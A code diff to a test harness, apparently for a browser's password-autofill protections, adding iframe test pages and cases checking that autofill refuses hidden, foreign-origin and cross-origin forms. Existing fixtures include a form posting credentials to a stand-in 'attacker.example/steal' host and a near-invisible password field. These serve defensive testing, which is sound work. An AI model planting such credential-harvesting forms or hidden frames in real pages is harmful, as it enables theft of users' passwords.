@@ -293,6 +293,14 @@ class TestServer:
                     body = '<html><body><form><input type="password" style="opacity:0.01;width:1px;height:1px;clip-path:inset(100%)"></form></body></html>'
                 elif path == "/pw-xorigin":
                     body = '<html><body><form action="https://attacker.example/steal"><input type="text" name="u"><input type="password" name="p"></form></body></html>'
+                elif path == "/pw-frame":
+                    body = '<iframe src="/pw-ok"></iframe>'
+                elif path == "/pw-frame-hidden":
+                    body = '<iframe style="display:none" src="/pw-ok"></iframe>'
+                elif path == "/pw-frame-foreign":
+                    body = f'<iframe src="http://127.0.0.2:{self.server.server_port}/pw-ok"></iframe>'
+                elif path == "/pw-frame-action":
+                    body = '<iframe src="/pw-xorigin"></iframe>'
                 elif path == "/pw-ok":
                     body = '<html><body><form action="/login"><input type="text" name="u"><input type="password" name="p"></form></body></html>'
                 elif path == "/reader-deep":
@@ -674,6 +682,10 @@ def main() -> int:
         for label, path, js, expected in [
             ("autofill stealth", "/pw-stealth", fill_js, "no_form"),
             ("autofill cross-origin", "/pw-xorigin", fill_js, "cross_origin_form"),
+            ("same-origin frame", "/pw-frame", fill_js.rstrip(';') + ' + "|" + frames[0].document.querySelector("[name=p]").value', "filled|secret"),
+            ("hidden frame", "/pw-frame-hidden", fill_js, "no_form"),
+            ("foreign frame", "/pw-frame-foreign", fill_js, "no_form"),
+            ("frame action", "/pw-frame-action", fill_js, "cross_origin_form"),
             ("autofill valid", "/pw-ok", fill_js, "filled"),
             ("pw gen cross-origin", "/pw-xorigin", gen_js, "cross_origin_form"),
             ("pw gen valid", "/pw-ok", gen_js, "filled"),
